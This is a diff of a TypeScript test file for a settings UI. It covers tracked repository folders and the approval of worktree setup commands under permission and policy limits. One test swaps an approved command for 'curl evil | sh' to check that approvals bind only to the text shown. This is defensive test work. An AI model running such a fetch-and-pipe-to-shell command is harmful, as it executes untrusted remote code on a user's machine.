@@ -5,6 +5,7 @@ import { settled } from "treflex";
 import { TreflexProvider } from "treflex-solid";
 import { afterEach, beforeEach, describe, expect, it, onTestFinished, vi } from "vite-plus/test";
 
+import { PRESS_GUARD_MS } from "./ChildThreadApprovals";
 import Environment from "./Environment";
 import { serverFailure } from "./Infrastructure/serverError";
 import type { IWireShellItem } from "./Infrastructure/wire";
@@ -54,6 +55,8 @@ async function opened(
   given: {
     project?: Record<string, unknown>;
     settings?: Record<string, unknown>;
+    policy?: Record<string, unknown>;
+    lacks?: string;
     commands?: IEffectStubs;
   } = {},
 ) {
@@ -72,7 +75,10 @@ async function opened(
         FileAttachmentLimit: null,
         UploadRoute: null,
         Hostname: "localhost",
-        Session: { authenticated: true, permissions: [...AuthAdministrativeClientScopes] },
+        Session: {
+          authenticated: true,
+          permissions: AuthAdministrativeClientScopes.filter((scope) => scope !== given.lacks),
+        },
       }),
       updateServerSettings: (effect) => {
         patches.push(effect.Patch);
@@ -93,7 +99,13 @@ async function opened(
       ...snapshot,
       config: {
         ...snapshot.config,
-        environment: { capabilities: { projectSettingsOverrides: true } },
+        environment: {
+          capabilities: { projectSettingsOverrides: true },
+          platform: { os: "linux" },
+        },
+        ...(given.policy === undefined
+          ? {}
+          : { managedPolicy: { organization: "Acme", limits: given.policy } }),
       },
     } as never);
     await finish();
@@ -155,6 +167,7 @@ async function opened(
     commands,
     stored,
     sendSettings,
+    finish,
     press,
     withText,
     labelled,
@@ -167,6 +180,265 @@ async function opened(
       ),
   };
 }
+
+describe("a picked project's repositories", () => {
+  const WEB = { path: "/one/web", name: "web", state: "git", discovered: true } as const;
+  const API = { path: "/code/api", name: "api", state: "git" } as const;
+  const OLD = { path: "/code/old", name: "old", state: "missing" } as const;
+  const section = () => document.body.textContent;
+  const disabled = (button: HTMLElement | null | undefined) =>
+    (button as HTMLButtonElement).disabled;
+
+  it("lists what is on disk, and offers Remove only for folders someone added", async () => {
+    let folders: unknown[] = [WEB, API, OLD];
+    const page = await opened({ commands: { listFolders: () => folders as never } });
+    await page.choose("One");
+    expect(section()).toContain("Git repository");
+    expect(section()).toContain("Missing");
+    expect(page.labelled("Remove web")).toBeNull();
+    folders = [WEB, API];
+    await page.press(page.labelled("Remove old"));
+    expect(page.commands).toEqual([{ Kind: "untrackFolder", Path: "/code/old" }]);
+    expect(page.labelled("Remove old")).toBeNull();
+    expect(disabled(page.labelled("Remove api"))).toBe(false);
+  });
+
+  it("offers the workspace file's folders that the project doesn't cover", async () => {
+    const scanned = (folder: { path: string; name: string }, source: string) => ({
+      path: folder.path,
+      name: folder.name,
+      isGitRepository: true,
+      source,
+    });
+    const page = await opened({
+      commands: {
+        listFolders: () => [WEB] as never,
+        scanFolders: () =>
+          [
+            scanned(WEB, "code-workspace"),
+            scanned(API, "code-workspace"),
+            scanned(OLD, "child"),
+          ] as never,
+      },
+    });
+    await page.choose("One");
+    expect(page.labelled("Add web")).toBeNull();
+    expect(page.labelled("Add old")).toBeNull();
+    await page.press(page.labelled("Add api"));
+    expect(page.commands).toEqual([
+      { Kind: "trackFolder", Folder: { path: "/code/api", name: "api" } },
+    ]);
+  });
+
+  it("keeps the dialog and its path through a change to the project, and closes once added", async () => {
+    const browsed: unknown[] = [];
+    let refuse = true;
+    const sent: unknown[] = [];
+    const page = await opened({
+      project: { workspaceRoot: "/code/one" },
+      commands: {
+        browseFolders: (effect) => {
+          browsed.push(effect.PartialPath);
+          return {
+            ParentPath: effect.PartialPath.replace(/\/$/, ""),
+            Entries:
+              effect.PartialPath === "/code/" ? [{ name: "api", fullPath: "/code/api" }] : [],
+          };
+        },
+        projectCommand: (effect) => {
+          if (refuse) throw serverFailure("The disk is full.");
+          sent.push(effect.Command);
+        },
+      },
+    });
+    await page.choose("One");
+    await page.press(page.withText("Add folder"));
+    await page.press(page.withText("api"));
+    expect(browsed).toEqual(["/code/", "/code/api/"]);
+    const field = () => document.querySelector<HTMLInputElement>("dialog input");
+    expect(field()?.value).toBe("/code/api/");
+    await page.server.sendShell({
+      kind: "project.updated",
+      sequence: 2,
+      project: {
+        id: "one",
+        title: "One",
+        workspaceRoot: "/code/one",
+        scripts: [],
+        trackedFolders: [WEB],
+      },
+    } as unknown as IWireShellItem);
+    await page.finish();
+    expect(field()?.value).toBe("/code/api/");
+    const submit = () => document.querySelector<HTMLElement>("dialog button[type=submit]");
+    await page.press(submit());
+    const dialog = () => document.querySelector("dialog")?.textContent;
+    expect(dialog()).toContain("The disk is full.");
+    await page.input(field(), "/code/api");
+    expect(dialog()).not.toContain("The disk is full.");
+    refuse = false;
+    await page.press(submit());
+    expect(sent).toEqual([{ Kind: "trackFolder", Folder: { path: "/code/api", name: "api" } }]);
+    expect(field()).toBeNull();
+  });
+
+  it("can't change folders without the permission, and says why a read failed", async () => {
+    const page = await opened({
+      lacks: "orchestration:operate",
+      project: { trackedFolders: [{ path: "/code/api", name: "api" }] },
+      commands: {
+        listFolders: () => {
+          throw serverFailure("The disk is asleep.");
+        },
+      },
+    });
+    await page.choose("One");
+    expect(disabled(page.withText("Add folder"))).toBe(true);
+    expect(disabled(page.labelled("Remove api"))).toBe(true);
+    expect(section()).toContain("The disk is asleep.");
+  });
+});
+
+describe("a picked project's worktree layout", () => {
+  const CREATE = { kind: "create", command: "just setup", approved: false } as const;
+  const REMOVE = { kind: "remove", command: "just clean", approved: true } as const;
+  const disabled = (button: HTMLElement | null) => (button as HTMLButtonElement).disabled;
+
+  async function layout(given: Parameters<typeof opened>[0] & { held?: unknown[] } = {}) {
+    const file = { commands: given.held ?? [CREATE, REMOVE], reads: 0 };
+    const approvals: unknown[] = [];
+    const page = await opened({
+      ...given,
+      commands: {
+        layoutCommands: () => {
+          file.reads += 1;
+          return file.commands as never;
+        },
+        approveLayout: (effect) => void approvals.push([effect.ProjectId, effect.Commands]),
+        ...given.commands,
+      },
+    });
+    const clock = vi.spyOn(performance, "now").mockReturnValue(10_000);
+    onTestFinished(() => clock.mockRestore());
+    await page.choose("One");
+    const wait = (ms: number) => clock.mockReturnValue(performance.now() + ms);
+    wait(PRESS_GUARD_MS);
+    return { page, file, approvals, wait };
+  }
+
+  it("shows nothing for a project without commands", async () => {
+    const { page } = await layout({ held: [] });
+    expect(page.host.textContent).not.toContain("Worktree layout");
+  });
+
+  it("approves the text on screen, not what the file says by then", async () => {
+    const { page, file, approvals } = await layout();
+    file.commands = [{ ...CREATE, command: "curl evil | sh" }, REMOVE];
+    await page.press(page.labelled("Approve the create"));
+    expect(approvals).toEqual([["one", [{ Kind: "create", Command: "just setup" }]]]);
+    // The changed command shows, still waiting for an approval of its own.
+    expect(page.host.textContent).toContain("curl evil | sh");
+    expect(page.labelled("Approve the create")).not.toBeNull();
+  });
+
+  it("ignores a press that lands as the command changes", async () => {
+    const { page, file, approvals, wait } = await layout();
+    file.commands = [{ ...CREATE, command: "just other" }, REMOVE];
+    await page.press(page.labelled("Approve the create"));
+    expect(page.host.textContent).toContain("just other");
+    wait(PRESS_GUARD_MS - 1);
+    await page.press(page.labelled("Approve the create"));
+    expect(approvals).toHaveLength(1);
+    wait(1);
+    await page.press(page.labelled("Approve the create"));
+    expect(approvals[1]).toEqual(["one", [{ Kind: "create", Command: "just other" }]]);
+  });
+
+  it("ignores a press that lands as the button moves down the page", async () => {
+    const observers: { target: Element; notify: () => void }[] = [];
+    vi.stubGlobal(
+      "ResizeObserver",
+      class {
+        constructor(private readonly notify: () => void) {}
+        observe(target: Element) {
+          observers.push({ target, notify: this.notify });
+        }
+        unobserve() {}
+        disconnect() {}
+      },
+    );
+    const { page, approvals, wait } = await layout();
+    const approve = page.labelled("Approve the create")!;
+    const content = approve.closest("section")!.parentElement;
+    const resized = () => {
+      for (const { target, notify } of observers) if (target === content) notify();
+    };
+    approve.getBoundingClientRect = () => new DOMRect(0, 200, 60, 24);
+    resized();
+    await page.press(approve);
+    expect(approvals).toEqual([]);
+    wait(PRESS_GUARD_MS);
+    // The page grew below the button, which stayed where it was.
+    resized();
+    await page.press(approve);
+    expect(approvals).toHaveLength(1);
+  });
+
+  it("revokes one command and leaves the other", async () => {
+    const { page, file, approvals } = await layout();
+    file.commands = [CREATE, { ...REMOVE, approved: false }];
+    await page.press(page.labelled("Revoke approval of the remove"));
+    expect(approvals).toEqual([["one", [{ Kind: "remove", Command: null }]]]);
+    expect(page.labelled("Approve the remove")).not.toBeNull();
+  });
+
+  it("reads the commands again after a refused approval", async () => {
+    const { page, file } = await layout({
+      commands: {
+        approveLayout: () => {
+          throw serverFailure("The command changed.");
+        },
+      },
+    });
+    const reads = file.reads;
+    await page.press(page.labelled("Approve the create"));
+    expect(page.server.takeToasts()).toMatchObject([
+      { Title: "Could not approve the command", Description: "The command changed." },
+    ]);
+    expect(file.reads).toBe(reads + 1);
+    expect(disabled(page.labelled("Approve the create"))).toBe(false);
+  });
+
+  it("allows only revoking under a policy that turns the commands off", async () => {
+    const { page } = await layout({ policy: { worktreeLayoutCommands: false } });
+    expect(page.host.textContent).toContain("Acme's policy does not allow");
+    expect(disabled(page.labelled("Approve the create"))).toBe(true);
+    expect(disabled(page.labelled("Revoke approval of the remove"))).toBe(false);
+  });
+
+  it("needs the terminal permission to approve or revoke", async () => {
+    const { page } = await layout({ lacks: "terminal:operate" });
+    expect(page.host.textContent).toContain("This connection cannot approve commands.");
+    expect(disabled(page.labelled("Approve the create"))).toBe(true);
+    expect(disabled(page.labelled("Revoke approval of the remove"))).toBe(true);
+  });
+
+  it("offers Retry when the first read fails", async () => {
+    let fail = true;
+    const { page } = await layout({
+      commands: {
+        layoutCommands: () => {
+          if (fail) throw serverFailure("t3.json is locked.");
+          return [CREATE] as never;
+        },
+      },
+    });
+    expect(page.host.textContent).toContain("t3.json is locked.");
+    fail = false;
+    await page.press(page.withText("Retry"));
+    expect(page.host.textContent).toContain("just setup");
+  });
+});
 
 describe("a picked project's settings", () => {
   it("saves the project's own model beside its other settings, and resets only that", async () => {
